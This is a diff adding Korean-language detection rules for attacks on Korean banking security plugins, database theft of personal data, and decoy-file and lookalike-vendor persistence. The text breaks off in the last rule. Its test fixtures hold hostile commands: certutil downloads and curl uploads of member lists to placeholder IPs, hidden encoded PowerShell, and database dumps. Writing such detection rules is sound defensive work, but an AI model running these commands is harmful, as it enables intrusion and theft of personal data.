@@ -1,0 +1,456 @@
+# 국내 환경 기타: 금융·공공 보안 프로그램 악용, 개인정보 대량 유출, 국내 표적 공격에서 자주 보이는 수법,
+# 한셀·한쇼 매크로, 한컴 업데이트 악용, ERP 클라이언트
+area: network-korea
+x_shellish: &shellish ['\cmd.exe', '\powershell.exe', '\pwsh.exe', '\wscript.exe', '\cscript.exe', '\mshta.exe', '\rundll32.exe', '\regsvr32.exe', '\hh.exe']
+x_krsec: &krsec ['\Wizvera\', 'Veraport', '\DreamSecurity\', 'MagicLine', '\INITECH\', 'CrossWeb', '\RaonSecure\', 'TouchEn', 'IPinside', 'AnySign', 'Delfino', 'nProtect', 'CrossEX']
+x_vendorword: &vendorword ['Hnc', 'Hancom', 'Hwp', 'AhnLab', 'V3', 'ALYac', 'ESTsoft', 'Kakao', 'Naver', 'Wizvera', 'Veraport', 'nProtect']
+x_userdir: &userdir ['\AppData\', '\Temp\', '\Users\Public\', '\ProgramData\']
+x_pii: &pii ['고객', '회원', '개인정보', '주민', '명단', '임직원']
+defaults:
+  logsource: {product: windows, category: process_creation}
+  tags: [sels.korea]
+rules:
+  # ---------------------------------------------------------------- 금융·공공 보안 프로그램
+  - key: veraport-spawns-shell
+    title: 보안 프로그램 설치 관리자(베라포트)가 명령창·스크립트를 실행함
+    description: 은행·공공 사이트의 보안 프로그램 설치 관리자인 위즈베라 베라포트가 cmd·PowerShell·스크립트 실행기를 띄웠다. 베라포트 배포 경로를 악용한 공급망 공격이 공개적으로 보고된 바 있어, 정상 설치 과정이 아닌지 확인해야 한다.
+    level: high
+    tags: [attack.initial_access, attack.t1195.002, attack.execution, attack.t1059]
+    falsepositives: [일부 보안 프로그램 설치 과정에서 배치 파일을 쓰는 경우 (명령줄 확인)]
+    detection:
+      sel_parent: {ParentImage|contains: ['\Wizvera\', 'veraport']}
+      sel_child: {Image|endswith: *shellish}
+      condition: all of sel_*
+    tests:
+      match:
+        - win: {EventID: 1, Channel: sysmon, Data: {ParentImage: 'C:\Program Files (x86)\Wizvera\Veraport20\veraport.exe', Image: 'C:\Windows\SysWOW64\cmd.exe', CommandLine: 'cmd /c C:\Users\kim\AppData\Local\Temp\svc_upd.exe'}}
+      nomatch:
+        - win: {EventID: 1, Channel: sysmon, Data: {ParentImage: 'C:\Program Files (x86)\Wizvera\Veraport20\veraport.exe', Image: 'C:\Users\kim\AppData\Local\Temp\Veraport\TouchEn_nxKey_Installer_32bit.exe', CommandLine: 'TouchEn_nxKey_Installer_32bit.exe /S'}}
+
+  - key: kr-banking-security-plugin-spawns-shell
+    title: 인터넷뱅킹·공공 보안 프로그램이 명령창·스크립트를 실행함
+    description: 매직라인·크로스웹·터치엔 nxKey·IPinside·AnySign·nProtect 같은 국내 금융·공공 보안 프로그램이 cmd·PowerShell·스크립트 실행기를 띄웠다. 이 프로그램들의 취약점을 노린 공격이 공개적으로 보고돼 있어 확인이 필요하다.
+    level: high
+    tags: [attack.execution, attack.t1203, attack.t1059, attack.initial_access, attack.t1195.002]
+    falsepositives: [보안 프로그램 자체 업데이트가 배치 파일을 쓰는 경우 (명령줄 확인)]
+    detection:
+      sel_parent:
+        ParentImage|contains: ['\DreamSecurity\', 'MagicLine', '\INITECH\', 'CrossWeb', '\RaonSecure\', 'TouchEn', 'IPinside', 'AnySign', 'Delfino', 'nProtect', 'CrossEX']
+      sel_child: {Image|endswith: *shellish}
+      condition: all of sel_*
+    tests:
+      match:
+        - win: {EventID: 1, Channel: sysmon, Data: {ParentImage: 'C:\Program Files (x86)\DreamSecurity\MagicLine4NP\MagicLineNP.exe', Image: 'C:\Windows\SysWOW64\WindowsPowerShell\v1.0\powershell.exe', CommandLine: 'powershell -nop -w hidden -enc SQBFAFgA'}}
+      nomatch:
+        - win: {EventID: 1, Channel: sysmon, Data: {ParentImage: 'C:\Program Files (x86)\DreamSecurity\MagicLine4NP\MagicLineNP.exe', Image: 'C:\Program Files (x86)\DreamSecurity\MagicLine4NP\MagicLineUpdate.exe', CommandLine: 'MagicLineUpdate.exe /check'}}
+
+  - key: kr-security-plugin-spawns-download-tool
+    title: 국내 보안 프로그램이 파일 다운로드 도구(certutil·bitsadmin·curl)를 실행함
+    description: 금융·공공 보안 프로그램이 Windows 다운로드 도구를 실행했다. 보안 프로그램이 해킹돼 추가 악성코드를 받아 오는 정황일 수 있다.
+    level: critical
+    tags: [attack.command_and_control, attack.t1105, attack.initial_access, attack.t1195.002]
+    falsepositives: [알려진 오탐 없음]
+    detection:
+      sel_parent: {ParentImage|contains: *krsec}
+      sel_child:
+        Image|endswith: ['\certutil.exe', '\bitsadmin.exe', '\curl.exe', '\wget.exe', '\ftp.exe']
+      condition: all of sel_*
+    tests:
+      match:
+        - win: {EventID: 1, Channel: sysmon, Data: {ParentImage: 'C:\Program Files (x86)\INITECH\CrossWeb\CrossWebEX.exe', Image: 'C:\Windows\System32\certutil.exe', CommandLine: 'certutil -urlcache -f http://203.0.113.180/a.dat C:\Users\Public\a.exe'}}
+      nomatch:
+        - win: {EventID: 1, Channel: sysmon, Data: {ParentImage: 'C:\Windows\System32\cmd.exe', Image: 'C:\Windows\System32\certutil.exe', CommandLine: 'certutil -store my'}}
+
+  - key: kr-security-plugin-writes-exe-odd-dir
+    title: 국내 보안 프로그램이 공용·시작프로그램 폴더에 실행 파일을 만듦
+    description: 금융·공공 보안 프로그램이 Public·시작프로그램 폴더에 exe·dll·스크립트를 썼다. 정상 설치는 자기 설치 폴더나 임시 폴더를 쓰므로, 공급망 공격으로 악성 파일이 떨어진 정황일 수 있다.
+    level: high
+    logsource: {product: windows, category: file_event}
+    tags: [attack.persistence, attack.t1547.001, attack.initial_access, attack.t1195.002]
+    falsepositives: [알려진 오탐 거의 없음]
+    detection:
+      sel_img: {Image|contains: *krsec}
+      sel_dir:
+        TargetFilename|contains: ['\Users\Public\', '\Start Menu\Programs\Startup\', '\Windows\Tasks\', '\AppData\Roaming\Microsoft\Windows\Templates\']
+      sel_ext:
+        TargetFilename|endswith: ['.exe', '.dll', '.scr', '.vbs', '.js', '.bat', '.cmd', '.ps1', '.hta']
+      condition: all of sel_*
+    tests:
+      match:
+        - win: {EventID: 11, Channel: sysmon, Data: {Image: 'C:\Program Files (x86)\Wizvera\Veraport20\veraport.exe', TargetFilename: 'C:\Users\Public\Libraries\svchost.exe'}}
+      nomatch:
+        - win: {EventID: 11, Channel: sysmon, Data: {Image: 'C:\Program Files (x86)\Wizvera\Veraport20\veraport.exe', TargetFilename: 'C:\Users\kim\AppData\Local\Temp\Veraport\AnySign4PC_Installer.exe'}}
+
+  - key: kr-security-plugin-loads-dll-user-dir
+    title: 국내 보안 프로그램이 임시·공용 폴더의 DLL 을 불러옴
+    description: 금융·공공 보안 프로그램 프로세스가 Temp·Public·AppData\Roaming 의 DLL 을 로드했다. 신뢰받는 보안 프로그램에 악성 DLL 을 끼워 넣어 실행하는 'DLL 사이드로딩' 수법일 수 있다.
+    level: medium
+    logsource: {product: windows, category: image_load}
+    tags: [attack.defense_evasion, attack.t1574.002]
+    falsepositives: [보안 프로그램 설치 중 임시 폴더에 풀린 자체 DLL (서명 확인)]
+    detection:
+      sel_img: {Image|contains: *krsec}
+      sel_dll:
+        ImageLoaded|contains: ['\Users\Public\', '\AppData\Roaming\', '\Windows\Temp\', '\AppData\Local\Temp\']
+      filter_signed: {Signed: 'true'}
+      condition: all of sel_* and not filter_signed
+    tests:
+      match:
+        - win: {EventID: 7, Channel: sysmon, Data: {Image: 'C:\Program Files (x86)\RaonSecure\TouchEn nxKey\TKMain.exe', ImageLoaded: 'C:\Users\Public\Libraries\wtsapi32.dll', Signed: 'false'}}
+      nomatch:
+        - win: {EventID: 7, Channel: sysmon, Data: {Image: 'C:\Program Files (x86)\RaonSecure\TouchEn nxKey\TKMain.exe', ImageLoaded: 'C:\Users\kim\AppData\Local\Temp\TouchEn\tkhelper.dll', Signed: 'true'}}
+
+  # ---------------------------------------------------------------- 개인정보 대량 유출
+  - key: db-dump-from-web-server-process
+    title: 웹 서버 프로세스가 데이터베이스 덤프(mysqldump 등)를 실행함
+    description: Apache·IIS·PHP·Tomcat 같은 웹 서버 프로세스가 mysqldump·sqlcmd·bcp 등을 직접 또는 명령창을 거쳐 실행했다. 웹셸로 회원 DB 를 통째로 빼내는 전형적인 개인정보 유출 수법이다.
+    level: critical
+    tags: [attack.collection, attack.t1005, attack.exfiltration, attack.t1048, attack.persistence, attack.t1505.003]
+    falsepositives: [웹 관리 화면에서 DB 백업 기능을 실행하는 경우 (드묾)]
+    detection:
+      sel_parent:
+        ParentImage|endswith: ['\httpd.exe', '\w3wp.exe', '\php-cgi.exe', '\php.exe', '\nginx.exe', '\tomcat.exe', '\tomcat8.exe', '\tomcat9.exe', '\java.exe']
+      sel_dump:
+        - Image|endswith: ['\mysqldump.exe', '\sqlcmd.exe', '\bcp.exe', '\pg_dump.exe', '\exp.exe', '\expdp.exe', '\osql.exe']
+        - CommandLine|contains: ['mysqldump', 'sqlcmd', 'bcp ', 'pg_dump', 'expdp']
+      condition: all of sel_*
+    tests:
+      match:
+        - win: {EventID: 1, Channel: sysmon, Data: {ParentImage: 'C:\APM_Setup\Server\Apache\bin\httpd.exe', Image: 'C:\Windows\System32\cmd.exe', CommandLine: 'cmd /c mysqldump -uroot -p1234 --all-databases > C:\APM_Setup\htdocs\data\a.sql'}}
+      nomatch:
+        - win: {EventID: 1, Channel: sysmon, Data: {ParentImage: 'C:\Windows\System32\svchost.exe', Image: 'C:\Program Files\MySQL\MySQL Server 8.0\bin\mysqldump.exe', CommandLine: 'mysqldump --single-transaction -u backup shopdb'}}
+
+  - key: db-dump-gnuboard-member-table
+    title: 그누보드 회원 테이블(g5_member)만 골라 덤프함
+    description: mysqldump 로 그누보드·영카트의 회원·주문 테이블만 따로 덤프했다. 정기 백업은 보통 DB 전체를 받으므로, 회원정보만 노린 유출 정황일 수 있다.
+    level: medium
+    tags: [attack.collection, attack.t1005]
+    falsepositives: [회원 테이블만 따로 백업하는 운영 스크립트]
+    detection:
+      sel_img:
+        - Image|endswith: '\mysqldump.exe'
+        - CommandLine|contains: 'mysqldump'
+      sel_tbl:
+        CommandLine|contains: ['g5_member', 'g4_member', 'g5_shop_order', 'g5_shop_cart']
+      condition: all of sel_*
+    tests:
+      match:
+        - win: {EventID: 1, Channel: sysmon, Data: {ParentImage: 'C:\Windows\System32\cmd.exe', Image: 'C:\Program Files\MySQL\MySQL Server 8.0\bin\mysqldump.exe', CommandLine: 'mysqldump -u root -p gnuboard g5_member > C:\Users\Public\m.sql'}}
+      nomatch:
+        - win: {EventID: 1, Channel: sysmon, Data: {ParentImage: 'C:\Windows\System32\cmd.exe', Image: 'C:\Program Files\MySQL\MySQL Server 8.0\bin\mysqldump.exe', CommandLine: 'mysqldump -u backup -p gnuboard > D:\backup\gnuboard_20261204.sql'}}
+
+  - key: db-cli-query-resident-number
+    title: DB 명령줄 도구로 주민등록번호 칼럼을 조회함
+    description: sqlcmd·mysql·psql·sqlplus 명령줄에서 주민번호(jumin·주민·resident) 칼럼을 SELECT 했다. 주민등록번호 대량 조회는 개인정보 유출 사고와 직결된다.
+    level: high
+    tags: [attack.collection, attack.t1005, attack.t1213]
+    falsepositives: [개인정보 파기·암호화 점검 작업]
+    detection:
+      sel_img:
+        Image|endswith: ['\sqlcmd.exe', '\osql.exe', '\mysql.exe', '\psql.exe', '\sqlplus.exe', '\mariadb.exe']
+      sel_sql: {CommandLine|contains: 'select'}
+      sel_col: {CommandLine|contains: ['jumin', '주민', 'resident']}
+      condition: all of sel_*
+    tests:
+      match:
+        - win: {EventID: 1, Channel: sysmon, Data: {ParentImage: 'C:\Windows\System32\cmd.exe', Image: 'C:\Program Files\Microsoft SQL Server\Client SDK\ODBC\170\Tools\Binn\SQLCMD.EXE', CommandLine: 'sqlcmd -S . -d ERP -Q "SELECT name, jumin_no, tel FROM customer" -o C:\Users\Public\c.txt'}}
+      nomatch:
+        - win: {EventID: 1, Channel: sysmon, Data: {ParentImage: 'C:\Windows\System32\cmd.exe', Image: 'C:\Program Files\Microsoft SQL Server\Client SDK\ODBC\170\Tools\Binn\SQLCMD.EXE', CommandLine: 'sqlcmd -S . -d ERP -Q "SELECT COUNT(*) FROM orders"'}}
+
+  - key: db-cli-into-outfile
+    title: MySQL 명령으로 조회 결과를 파일로 내보냄 (INTO OUTFILE)
+    description: mysql 명령줄에서 SELECT ... INTO OUTFILE/DUMPFILE 을 실행했다. 테이블 내용을 파일로 떨어뜨려 빼내거나 웹 폴더에 웹셸을 쓰는 데 악용된다.
+    level: high
+    tags: [attack.collection, attack.t1005, attack.persistence, attack.t1505.003]
+    falsepositives: [DBA 의 데이터 추출 작업]
+    detection:
+      sel_img:
+        - Image|endswith: ['\mysql.exe', '\mariadb.exe']
+        - CommandLine|contains: 'mysql '
+      sel_out: {CommandLine|contains: ['into outfile', 'into dumpfile']}
+      condition: all of sel_*
+    tests:
+      match:
+        - win: {EventID: 1, Channel: sysmon, Data: {ParentImage: 'C:\Windows\System32\cmd.exe', Image: 'C:\Program Files\MySQL\MySQL Server 8.0\bin\mysql.exe', CommandLine: 'mysql -uroot -e "select mb_id,mb_hp from gnuboard.g5_member into outfile ''C:/Users/Public/m.csv''"'}}
+      nomatch:
+        - win: {EventID: 1, Channel: sysmon, Data: {ParentImage: 'C:\Windows\System32\cmd.exe', Image: 'C:\Program Files\MySQL\MySQL Server 8.0\bin\mysql.exe', CommandLine: 'mysql -uroot -e "show databases"'}}
+
+  - key: db-bcp-export
+    title: bcp 로 MS-SQL 테이블 데이터를 파일로 대량 내보냄
+    description: bcp 의 out·queryout 옵션으로 테이블을 파일로 내보냈다. ERP·고객 DB 를 통째로 빼내는 데 쓰일 수 있다.
+    level: medium
+    tags: [attack.collection, attack.t1005, attack.exfiltration, attack.t1048]
+    falsepositives: [DBA 의 정기 데이터 이관 작업]
+    detection:
+      sel_img:
+        - Image|endswith: '\bcp.exe'
+        - OriginalFileName: bcp.exe
+      sel_out: {CommandLine|contains: [' out ', ' queryout ']}
+      condition: all of sel_*
+    tests:
+      match:
+        - win: {EventID: 1, Channel: sysmon, Data: {ParentImage: 'C:\Windows\System32\cmd.exe', Image: 'C:\Program Files\Microsoft SQL Server\Client SDK\ODBC\170\Tools\Binn\bcp.exe', CommandLine: 'bcp ERP.dbo.customer out C:\Users\Public\c.dat -c -T'}}
+      nomatch:
+        - win: {EventID: 1, Channel: sysmon, Data: {ParentImage: 'C:\Windows\System32\cmd.exe', Image: 'C:\Program Files\Microsoft SQL Server\Client SDK\ODBC\170\Tools\Binn\bcp.exe', CommandLine: 'bcp ERP.dbo.import_tmp in D:\load\items.dat -c -T'}}
+
+  - key: archive-korean-pii-named-files
+    title: 고객·회원·개인정보 이름이 붙은 파일·폴더를 압축함
+    description: 압축 프로그램이나 PowerShell 로 이름에 '고객', '회원', '개인정보', '주민', '명단' 이 들어간 파일을 묶었다. 개인정보를 한꺼번에 빼내기 직전의 준비 동작일 수 있다.
+    level: medium
+    tags: [attack.collection, attack.t1560.001]
+    falsepositives: [담당자의 정상 백업·이관 작업]
+    detection:
+      sel_tool:
+        - Image|endswith: ['\7z.exe', '\7za.exe', '\7zG.exe', '\rar.exe', '\WinRAR.exe', '\bz.exe', '\Bandizip.exe', '\tar.exe']
+        - CommandLine|contains: 'Compress-Archive'
+      sel_name: {CommandLine|contains: *pii}
+      condition: all of sel_*
+    tests:
+      match:
+        - win: {EventID: 1, Channel: sysmon, Data: {ParentImage: 'C:\Windows\System32\cmd.exe', Image: 'C:\Program Files\7-Zip\7z.exe', CommandLine: '7z a -p1q2w C:\Users\Public\x.7z "D:\영업\고객DB_2026.xlsx"'}}
+      nomatch:
+        - win: {EventID: 1, Channel: sysmon, Data: {ParentImage: 'C:\Windows\System32\cmd.exe', Image: 'C:\Program Files\7-Zip\7z.exe', CommandLine: '7z a D:\backup\견적서.7z "D:\영업\견적서"'}}
+
+  - key: upload-korean-pii-named-files
+    title: 고객·회원·개인정보 이름이 붙은 파일을 외부로 업로드함
+    description: curl 업로드 옵션이나 PowerShell 업로드 명령으로 이름에 '고객', '회원', '개인정보', '주민' 등이 들어간 파일을 전송했다. 개인정보 유출이 진행 중인 정황이다.
+    level: high
+    tags: [attack.exfiltration, attack.t1048, attack.t1567]
+    falsepositives: [승인된 외부 시스템으로의 자료 전송]
+    detection:
+      sel_tool:
+        - CommandLine|contains|all: ['curl', ' -F ']
+        - CommandLine|contains|all: ['curl', ' -T ']
+        - CommandLine|contains|all: ['curl', '--upload-file']
+        - CommandLine|contains|all: ['Invoke-WebRequest', '-InFile']
+        - CommandLine|contains|all: ['Invoke-RestMethod', '-InFile']
+        - CommandLine|contains: ['UploadFile(', 'rclone copy', 'rclone.exe copy']
+      sel_name: {CommandLine|contains: *pii}
+      condition: all of sel_*
+    tests:
+      match:
+        - win: {EventID: 1, Channel: sysmon, Data: {ParentImage: 'C:\Windows\System32\cmd.exe', Image: 'C:\Windows\System32\curl.exe', CommandLine: 'curl -F "file=@D:\영업\회원명단_전체.xlsx" http://203.0.113.181/up'}}
+      nomatch:
+        - win: {EventID: 1, Channel: sysmon, Data: {ParentImage: 'C:\Windows\System32\cmd.exe', Image: 'C:\Windows\System32\curl.exe', CommandLine: 'curl -o D:\다운로드\회원가입안내.pdf https://www.example.com/guide.pdf'}}
+
+  # ---------------------------------------------------------------- 국내 표적 공격 수법
+  - key: chm-korean-named-opened-from-user-dir
+    title: 한국어 이름의 도움말(CHM) 파일이 사용자 폴더에서 열림
+    description: hh.exe 가 다운로드·바탕화면·임시 폴더에 있는 한국어 이름의 CHM 파일을 열었다. '사용설명서.chm' 같은 미끼 파일에 스크립트를 숨기는 수법이 국내 표적 공격에서 반복적으로 쓰였다.
+    level: medium
+    tags: [attack.defense_evasion, attack.t1218.001, attack.execution, attack.t1204.002]
+    falsepositives: [국내 소프트웨어의 한국어 도움말을 내려받아 여는 경우]
+    detection:
+      sel_img:
+        - Image|endswith: '\hh.exe'
+        - OriginalFileName: HH.exe
+      sel_name:
+        CommandLine|re: '[가-힣][^\\]*\.chm'
+      sel_dir:
+        CommandLine|contains: ['\Downloads\', '\Desktop\', '\AppData\Local\Temp\', '\Documents\', '\INetCache\']
+      condition: all of sel_*
+    tests:
+      match:
+        - win: {EventID: 1, Channel: sysmon, Data: {ParentImage: 'C:\Windows\explorer.exe', Image: 'C:\Windows\hh.exe', CommandLine: '"C:\Windows\hh.exe" "C:\Users\kim\Downloads\2026 연말정산 안내.chm"'}}
+      nomatch:
+        - win: {EventID: 1, Channel: sysmon, Data: {ParentImage: 'C:\Program Files (x86)\HNC\Office 2022\HOffice120\Bin\Hwp.exe', Image: 'C:\Windows\hh.exe', CommandLine: '"C:\Windows\hh.exe" "C:\Program Files (x86)\HNC\Office 2022\HOffice120\Help\한글도움말.chm"'}}
+
+  - key: lnk-powershell-reads-own-payload
+    title: 바로가기(LNK) 파일 안에 숨긴 내용을 PowerShell 이 꺼내 실행함
+    description: PowerShell·cmd 명령줄이 .lnk 파일을 바이트 단위로 읽거나 찾아(findstr) 내용을 꺼낸다. 용량이 큰 악성 바로가기 안에 문서와 악성코드를 숨겨 두고 임시 폴더에 풀어 실행하는 국내 표적 공격의 대표 수법이다.
+    level: high
+    tags: [attack.execution, attack.t1204.002, attack.t1059.001, attack.defense_evasion, attack.t1027.009]
+    falsepositives: [알려진 오탐 없음]
+    detection:
+      sel_lnk: {CommandLine|contains: '.lnk'}
+      sel_read:
+        CommandLine|contains: ['ReadAllBytes', '-Encoding Byte', '-AsByteStream', 'FileStream', '.Seek(', 'Get-Content', 'findstr', 'Skip(', 'SubArray']
+      sel_img:
+        Image|endswith: ['\powershell.exe', '\pwsh.exe', '\cmd.exe']
+      condition: all of sel_*
+    tests:
+      match:
+        - win: {EventID: 1, Channel: sysmon, Data: {ParentImage: 'C:\Windows\explorer.exe', Image: 'C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe', CommandLine: 'powershell -w hidden $b=[IO.File]::ReadAllBytes(''C:\Users\kim\Downloads\통일정책 설문.hwp.lnk''); [IO.File]::WriteAllBytes("$env:TEMP\a.hwp",$b[4096..90000])'}}
+      nomatch:
+        - win: {EventID: 1, Channel: sysmon, Data: {ParentImage: 'C:\Windows\explorer.exe', Image: 'C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe', CommandLine: 'powershell Get-ChildItem C:\Users\kim\Desktop\*.lnk | Measure-Object'}}
+
+  - key: mshta-korean-named-decoy
+    title: 한국어 이름의 HTA 파일·주소를 mshta 로 실행함
+    description: mshta.exe 의 명령줄에 한국어 파일 이름(예 '인사발령 안내.hta')이나 한국어가 들어간 주소가 있다. 국내 사용자를 노린 미끼 이름으로 스크립트를 실행시키는 수법이다.
+    level: high
+    tags: [attack.defense_evasion, attack.t1218.005, attack.execution, attack.t1204.002]
+    falsepositives: [국내 업무 프로그램이 한국어 이름의 HTA 를 쓰는 경우 (드묾)]
+    detection:
+      sel_img:
+        - Image|endswith: '\mshta.exe'
+        - OriginalFileName: MSHTA.EXE
+      sel_ko: {CommandLine|re: '[가-힣]'}
+      condition: all of sel_*
+    tests:
+      match:
+        - win: {EventID: 1, Channel: sysmon, Data: {ParentImage: 'C:\Windows\explorer.exe', Image: 'C:\Windows\System32\mshta.exe', CommandLine: '"C:\Windows\System32\mshta.exe" "C:\Users\kim\Downloads\인사발령 안내.hta"'}}
+      nomatch:
+        - win: {EventID: 1, Channel: sysmon, Data: {ParentImage: 'C:\Windows\explorer.exe', Image: 'C:\Windows\System32\mshta.exe', CommandLine: '"C:\Windows\System32\mshta.exe" "C:\Program Files\Vendor\setup\welcome.hta"'}}
+
+  - key: script-host-korean-named-script-user-dir
+    title: 다운로드·임시 폴더의 한국어 이름 스크립트(VBS·JS)가 실행됨
+    description: wscript·cscript 가 다운로드·바탕화면·임시 폴더에 있는 한국어 이름의 스크립트를 실행했다. '견적서 확인.vbs' 처럼 업무 문서를 가장한 악성 스크립트일 가능성이 높다.
+    level: medium
+    tags: [attack.execution, attack.t1059.005, attack.t1059.007, attack.t1204.002]
+    falsepositives: [사내에서 배포한 한국어 이름의 업무 스크립트]
+    detection:
+      sel_img:
+        Image|endswith: ['\wscript.exe', '\cscript.exe']
+      sel_name:
+        CommandLine|re: '(?i)[가-힣][^\\]*\.(vbs|vbe|js|jse|wsf|wsh)'
+      sel_dir:
+        CommandLine|contains: ['\Downloads\', '\Desktop\', '\AppData\Local\Temp\', '\INetCache\', '\Documents\']
+      condition: all of sel_*
+    tests:
+      match:
+        - win: {EventID: 1, Channel: sysmon, Data: {ParentImage: 'C:\Windows\explorer.exe', Image: 'C:\Windows\System32\wscript.exe', CommandLine: 'wscript.exe "C:\Users\kim\Downloads\세금계산서 확인.vbs"'}}
+      nomatch:
+        - win: {EventID: 1, Channel: sysmon, Data: {ParentImage: 'C:\Windows\explorer.exe', Image: 'C:\Windows\System32\wscript.exe', CommandLine: 'wscript.exe "\\fs01\netlogon\로그온.vbs"'}}
+
+  - key: korean-doc-name-double-extension-exec
+    title: 한국어 문서 이름으로 위장한 실행 파일(이중 확장자)이 실행됨
+    description: 예를 들어 '계약서.pdf.exe', '사진.jpg.scr' 처럼 한국어 이름 + 문서 확장자 뒤에 실행 확장자가 붙은 파일이 실행됐다. 확장자 숨김을 노려 문서를 연 것처럼 속이는 악성코드다.
+    level: high
+    tags: [attack.defense_evasion, attack.t1036.007, attack.execution, attack.t1204.002]
+    falsepositives: [알려진 오탐 없음]
+    detection:
+      sel:
+        Image|re: '(?i)[가-힣][^\\]*\.(pdf|docx?|xlsx?|pptx?|cell|show|jpe?g|png|gif|zip|txt)\s*\.(exe|scr|com|pif)$'
+      condition: sel
+    tests:
+      match:
+        - win: {EventID: 1, Channel: sysmon, Data: {ParentImage: 'C:\Windows\explorer.exe', Image: 'C:\Users\kim\Downloads\2026년 근로계약서.pdf.exe', CommandLine: 'x'}}
+      nomatch:
+        - win: {EventID: 1, Channel: sysmon, Data: {ParentImage: 'C:\Windows\explorer.exe', Image: 'C:\Users\kim\Downloads\한컴오피스 뷰어 설치.exe', CommandLine: 'x'}}
+
+  - key: hancom-binary-masquerade-path
+    title: 한컴오피스 프로그램 이름을 흉내 낸 파일이 한컴 설치 폴더 밖에서 실행됨
+    description: Hwp.exe·HCell.exe·HncUpdate.exe·gbb.exe 같은 한컴오피스 프로그램 이름의 파일이 HNC 설치 폴더가 아닌 곳에서 실행됐다. 익숙한 이름으로 위장한 악성코드다.
+    level: high
+    tags: [attack.defense_evasion, attack.t1036.005]
+    falsepositives: [한컴오피스를 기본 경로가 아닌 곳에 설치한 경우]
+    detection:
+      sel:
+        Image|endswith: ['\Hwp.exe', '\HwpViewer.exe', '\Hword.exe', '\HCell.exe', '\HShow.exe', '\HncUpdate.exe', '\HncUpdateTray.exe', '\gbb.exe']
+      filter_hnc:
+        Image|contains: ['\HNC\', '\Hancom']
+      condition: sel and not filter_hnc
+    tests:
+      match:
+        - win: {EventID: 1, Channel: sysmon, Data: {ParentImage: 'C:\Windows\System32\wscript.exe', Image: 'C:\Users\kim\AppData\Roaming\Microsoft\Network\HncUpdate.exe', CommandLine: 'HncUpdate.exe /s'}}
+      nomatch:
+        - win: {EventID: 1, Channel: sysmon, Data: {ParentImage: 'C:\Windows\System32\svchost.exe', Image: 'C:\Program Files (x86)\HNC\Office 2022\HncUpdate\HncUpdate.exe', CommandLine: '"C:\Program Files (x86)\HNC\Office 2022\HncUpdate\HncUpdate.exe" /auto'}}
+
+  - key: startup-script-korean-vendor-lookalike
+    title: 시작프로그램 폴더에 국산 프로그램 이름을 흉내 낸 스크립트가 생김
+    description: 시작프로그램 폴더에 Hnc·AhnLab·V3·ALYac·Kakao 등 국산 프로그램 이름을 단 VBS·JS·배치 파일이 만들어졌다. 정상 제품은 시작프로그램에 스크립트를 두지 않으므로 위장한 지속 실행 악성코드다.
+    level: high
+    logsource: {product: windows, category: file_event}
+    tags: [attack.persistence, attack.t1547.001, attack.defense_evasion, attack.t1036.005]
+    falsepositives: [알려진 오탐 없음]
+    detection:
+      sel_dir: {TargetFilename|contains: '\Start Menu\Programs\Startup\'}
+      sel_ext:
+        TargetFilename|endswith: ['.vbs', '.vbe', '.js', '.jse', '.wsf', '.bat', '.cmd', '.ps1', '.hta']
+      sel_name: {TargetFilename|contains: *vendorword}
+      condition: all of sel_*
+    tests:
+      match:
+        - win: {EventID: 11, Channel: sysmon, Data: {Image: 'C:\Windows\System32\wscript.exe', TargetFilename: 'C:\Users\kim\AppData\Roaming\Microsoft\Windows\Start Menu\Programs\Startup\AhnLabUpdate.vbs'}}
+      nomatch:
+        - win: {EventID: 11, Channel: sysmon, Data: {Image: 'C:\Program Files (x86)\Kakao\KakaoTalk\KakaoTalk.exe', TargetFilename: 'C:\Users\kim\AppData\Roaming\Microsoft\Windows\Start Menu\Programs\Startup\KakaoTalk.lnk'}}
+
+  - key: schtasks-korean-vendor-lookalike
+    title: 국산 프로그램 이름을 흉내 낸 예약 작업이 사용자 폴더의 파일을 실행하도록 등록됨
+    description: schtasks 로 Hnc·AhnLab·V3·ALYac·Kakao 같은 이름의 예약 작업을 만들었는데, 실행 대상이 AppData·Temp·Public 또는 스크립트 실행기다. 정상 업데이트 작업처럼 보이게 위장한 지속 실행 수법이다.
+    level: high
+    tags: [attack.persistence, attack.t1053.005, attack.defense_evasion, attack.t1036.004]
+    falsepositives: [사용자 폴더에 설치되는 일부 국산 프로그램 업데이트]
+    detection:
+      sel_img:
+        - Image|endswith: '\schtasks.exe'
+        - OriginalFileName: schtasks.exe
+      sel_create: {CommandLine|contains: '/create'}
+      sel_name: {CommandLine|contains: *vendorword}
+      sel_target:
+        CommandLine|contains: ['\AppData\', '\Temp\', '\Users\Public\', 'wscript', 'mshta', 'powershell', 'rundll32', 'regsvr32']
+      condition: all of sel_*
+    tests:
+      match:
+        - win: {EventID: 1, Channel: sysmon, Data: {ParentImage: 'C:\Windows\System32\cmd.exe', Image: 'C:\Windows\System32\schtasks.exe', CommandLine: 'schtasks /create /f /sc onlogon /tn "HncUpdateCheck" /tr "wscript.exe C:\Users\kim\AppData\Roaming\Hnc\chk.vbs"'}}
+      nomatch:
+        - win: {EventID: 1, Channel: sysmon, Data: {ParentImage: 'C:\Windows\System32\msiexec.exe', Image: 'C:\Windows\System32\schtasks.exe', CommandLine: 'schtasks /create /f /sc daily /tn "\AhnLab\V3Lite Update" /tr "C:\Program Files\AhnLab\V3Lite40\V3LiteUp.exe /auto"'}}
+
+  - key: runkey-korean-vendor-lookalike-user-dir
+    title: 국산 프로그램 이름의 자동 실행(Run) 항목이 사용자 폴더 파일을 가리킴
+    description: 레지스트리 Run 키에 Hnc·AhnLab·V3·ALYac·Kakao 같은 이름의 항목이 생겼는데 실행 경로가 AppData·Temp·Public 이거나 스크립트 실행기다. 정상 제품처럼 위장한 지속 실행 악성코드의 흔적이다.
+    level: high
+    logsource: {product: windows, category: registry_set}
+    tags: [attack.persistence, attack.t1547.001, attack.defense_evasion, attack.t1036.005]
+    falsepositives: [사용자 폴더에 설치되는 일부 국산 프로그램]
+    detection:
+      sel_key: {TargetObject|contains: ['\CurrentVersion\Run\', '\CurrentVersion\RunOnce\']}
+      sel_name: {TargetObject|contains: *vendorword}
+      sel_val:
+        Details|contains: ['\AppData\', '\Temp\', '\Users\Public\', 'wscript', 'mshta', 'powershell', 'rundll32', 'regsvr32']
+      condition: all of sel_*
+    tests:
+      match:
